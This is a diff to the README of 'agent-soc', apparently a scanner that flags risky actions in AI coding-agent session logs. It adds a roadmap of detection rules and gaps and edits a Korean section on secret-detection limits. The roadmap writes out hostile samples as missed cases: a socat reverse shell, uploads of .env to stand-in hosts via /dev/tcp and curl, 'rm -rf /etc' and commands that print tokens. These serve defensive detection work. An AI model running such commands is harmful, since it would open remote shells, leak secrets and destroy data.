@@ -872,6 +872,73 @@ Read these before relying on a report:
 agent-soc scan rollout.jsonl rollout.jsonl.zst opencode.db
 ```
 
+## Roadmap
+
+Open work, with the most useful items first. The examples show what `main` did on
+2026-12-30.
+
+**Rules added after 0.4.1**
+
+- **Use the parsed commands.** Some of these rules split or search the text of a
+  command themselves. The older rules get each command from `_follow_scripts` in
+  `rules.py`.
+  - They miss a command on the second line, as in `echo a` followed by
+    `ngrok http 3000`: `ACTIVE_RECON_SCAN`, `ANTI_FORENSICS`, `REMOTE_TUNNEL`,
+    `SCREEN_CAPTURE_COMMAND`, `SHADOW_COPY_DELETION`, `SHELL_ENV_HIJACK` and
+    `WINDOWS_EVENT_LOG_CLEAR`.
+  - They report text that is only printed, searched for or committed, as in
+    `git commit -m "Document ufw disable"`: `CLOUD_METADATA_ACCESS`,
+    `CRYPTO_MINER_EXECUTION`, `DYNAMIC_LINKER_INJECTION`, `FIREWALL_DISABLEMENT`,
+    `MAC_POLICY_DISABLEMENT`, `PASSWORD_DUMP_ATTEMPT`, `PERSISTENCE_MECHANISM`,
+    `REMOTE_DESKTOP_ENABLEMENT`, `REVERSE_SHELL`, `SECURITY_TOOL_DISABLEMENT` and
+    `WINDOWS_EVENT_LOG_CLEAR`.
+- **Report one action once.** `ufw disable` is a `FIREWALL_DISABLEMENT` and a
+  `SAFETY_CHECK_DISABLED`, and `aws s3 rb s3://bucket --force` is a
+  `CLOUD_RESOURCE_DELETION` and a `DATA_DESTRUCTION`. `TOKEN=$(gh auth token)` is high
+  in `CLOUD_CREDENTIAL_HARVEST`, but low in `CREDENTIAL_ACCESS`, because the token is
+  not printed.
+
+**Reports that are easier to read**
+
+- **Group writes outside the workspace.** Twelve new files in one folder give twelve
+  medium `WRITE_OUTSIDE_WORKSPACE` findings. The first one in a folder is enough. The
+  notes and plans of Claude Code itself (`~/.claude/projects/*/memory/`,
+  `~/.claude/plans/`) can be low.
+- **Show the part that matched.** The excerpt of a long command ends after 180
+  characters, often before the reason for the finding. `DESTRUCTIVE_RM` shows the right
+  command. `REMOTE_CODE_EXECUTION`, `REVERSE_SHELL`, `SELF_PERMISSION_CHANGE`,
+  `SENSITIVE_PATH_WRITE`, `WRITE_OUTSIDE_WORKSPACE` and others do not. Secrets have to
+  be masked before the text is cut.
+- **Lower the severity of configs in temporary directories.** No agent reads the file
+  of `D=$(mktemp -d); echo '{}' > "$D/.mcp.json"` by itself, but it is a high
+  `SELF_PERMISSION_CHANGE`.
+
+**Detection gaps**
+
+- **Remote shells:** `socat TCP:host:4444 EXEC:/bin/sh` is not reported. Python code
+  with `socket` and `os.dup2` is only a low `OUTBOUND_NETWORK`.
+- **Uploads:** `cat .env > /dev/tcp/host/4444` is only a medium
+  `WRITE_OUTSIDE_WORKSPACE`. `while read l; do curl "https://x.example/$l"; done < .env`
+  and `cat .env | xargs -I{} curl https://x.example/{}` count as plain requests.
+- **Credentials that are neither reported nor masked:** the passwords of `zip -P`,
+  `unzip -P`, `7z -p`, `ldapsearch -w`, `htpasswd -b` and `smbclient -U user%...`, blocks
+  in YAML (`password: |`), lists (`tokens = ["..."]`) and Makefiles
+  (`API_TOKEN := ...`). The sample `sk-1234567890abcdef...`, on the other hand, is
+  reported.
+- **Commands that print credentials:** `docker inspect`, `docker compose config`,
+  `terraform output` and `echo "${GITHUB_TOKEN:0:20}"`.
+- **Commands that destroy data:** `ALTER TABLE ... DROP COLUMN`, `UPDATE` without
+  `WHERE`, `git stash drop`, `git gc --prune=now` and `git worktree remove --force`.
+- **Nested commands:** `curl -k` in `ssh host "..."` is missed. So are
+  `"$(case $x in a) rm -rf /etc;; esac)"` and a script that Python code writes and the
+  shell then runs.
+
+**Before the next release**
+
+- [What it detects](#what-it-detects) lists 23 of the 52 rules, and the changelog has no
+  entries for the pull requests after
+  [#205](https://github.com/cynkai/agent-soc/pull/205).
+
 ## Development
 
 ```bash
@@ -984,8 +1051,9 @@ agent-soc config-audit mcp < .mcp.json  # 명시적으로 넘긴 설정만 검�
 
 - 정규식 기반 시크릿 탐지는 알려진 형식과, `dbPassword`·`--api-key`·
   `curl -u user:...`처럼 이름으로 자격증명임을 알 수 있는 값만 잡습니다. 새로운
-  형식·다른 이름·부분 값·인코딩된 값과, `mysql -p...`처럼 짧은 옵션에 붙여 쓴
-  비밀번호는 놓칠 수 있습니다. `token = getToken()`처럼 값이 코드·경로·안내문으로
+  형식·다른 이름·부분 값·인코딩된 값은 놓칠 수 있습니다. `mysql -p...`와
+  `sshpass -p`처럼 흔한 명령의 비밀번호 옵션은 잡지만, `zip -P`처럼 놓치는 것도
+  있습니다. `token = getToken()`처럼 값이 코드·경로·안내문으로
   읽히면 보고하지 않으므로, 단어로만 된 토큰이나 비밀번호도 놓칠 수 있습니다.
   `token = os.getenv("API_TOKEN", "...")`처럼 코드 안에 있는 문자열은 무작위로
   보일 때만 보고합니다.
@@ -1025,5 +1093,6 @@ agent-soc config-audit mcp < .mcp.json  # 명시적으로 넘긴 설정만 검�
   알 수 없는 이벤트는 건너뛸 수 있고 중첩 셸과 heredoc의 리다이렉트 판별에는
   한계가 있습니다.
 
+남은 작업은 [Roadmap](#roadmap)에 예시와 함께 적어 두었습니다.
 경쟁 도구 조사, 빈 틈(웨지), 세션 로그 형식 조사, 배포 채널 논의는
 [`docs/RESEARCH.md`](https://github.com/cynkai/agent-soc/blob/main/docs/RESEARCH.md)에 정리되어 있습니다.
